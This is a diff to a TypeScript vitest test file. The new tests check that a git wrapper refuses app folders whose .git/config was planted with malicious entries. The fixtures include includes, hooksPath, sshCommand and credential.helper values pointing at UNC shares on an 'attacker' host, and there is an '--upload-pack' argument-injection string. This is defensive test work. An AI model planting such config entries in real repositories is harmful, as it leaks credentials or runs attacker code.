@@ -3,6 +3,7 @@ import { existsSync, readFileSync, readdirSync, symlinkSync } from 'node:fs'
 import { mkdir, readFile, rm, writeFile } from 'node:fs/promises'
 import path from 'node:path'
 import { describe, expect, it } from 'vitest'
+import { gitConfigProblem } from '../src/main/factoryPublish'
 import { createAppGit } from '../src/main/factoryStations/appGit'
 import { tempDir } from './helpers'
 
@@ -275,5 +276,46 @@ exit 0
     await expect(g.restore(sha, ['../outside'])).rejects.toThrow('inside the app folder')
     await expect(g.restore('HEAD', ['a'])).rejects.toThrow('full commit id')
     await expect(g.exportTo('--upload-pack=x', 'y')).rejects.toThrow('full commit id')
+  })
+})
+
+describe('a planted config include in the app folder’s .git (the Windows credential leak)', () => {
+  const plants: [string, string][] = [
+    ['an include of a UNC share', '[include]\n\tpath = \\\\attacker\\share\\cfg\n'],
+    ['an include of a local file', '[include]\n\tpath = /tmp/other-config\n'],
+    ['an includeIf', '[includeIf "gitdir:/"]\n\tpath = ../x\n'],
+    ['an uppercase, spaced section', '[ INCLUDE ]\n\tpath = x\n'],
+    ['a value that is a UNC path', '[core]\n\thooksPath = \\\\attacker\\share\n'],
+    ['a value that is a double-slash path', '[core]\n\tsshCommand = //attacker/share/ssh\n'],
+    ['a quoted UNC path', '[credential]\n\thelper = "\\\\attacker\\share\\h"\n']
+  ]
+
+  it.each(plants)('refuses %s before git reads anything, and says nothing of the path', async (_name, text) => {
+    const { dir, g, sha } = await repo({ 'a.txt': 'a' })
+    await writeFile(path.join(dir, '.git', 'config'), `${readFileSync(path.join(dir, '.git', 'config'), 'utf8')}${text}`)
+    for (const act of [() => g.head(), () => g.status(), () => g.isAncestor(sha, sha), () => g.lsTree(sha), () => g.commitAll('x', 'Foreman-Factory-Build: o1/1'), () => g.mirrorCommit(sha, path.join(dir, '..', `m-${Date.now()}.git`))]) {
+      await expect(act()).rejects.toThrow(/won’t run git in it|outside the app folder/)
+    }
+    await expect(g.head()).rejects.toThrow(/\.git\/config/)
+    expect(gitConfigProblem(dir)).toMatch(/won’t run git in it/)
+    expect(gitConfigProblem(dir)).not.toContain(dir)
+  })
+
+  it('refuses the worktree config too', async () => {
+    const { dir, g } = await repo({ 'a.txt': 'a' })
+    await writeFile(path.join(dir, '.git', 'config.worktree'), '[include]\n\tpath = x\n')
+    await expect(g.head()).rejects.toThrow(/config\.worktree/)
+  })
+
+  it('leaves an ordinary config alone: remotes, branches, user and https urls', async () => {
+    const { dir, g, sha } = await repo({ 'a.txt': 'a' })
+    plain(dir, ['config', 'remote.origin.url', 'https://github.com/acme/widgets.git'])
+    plain(dir, ['config', 'user.name', 'Someone'])
+    expect(gitConfigProblem(dir)).toBeUndefined()
+    expect(await g.head()).toBe(sha)
+  })
+
+  it('has nothing to check in a folder with no .git', async () => {
+    expect(gitConfigProblem(await tempDir('factory-nogit-'))).toBeUndefined()
   })
 })
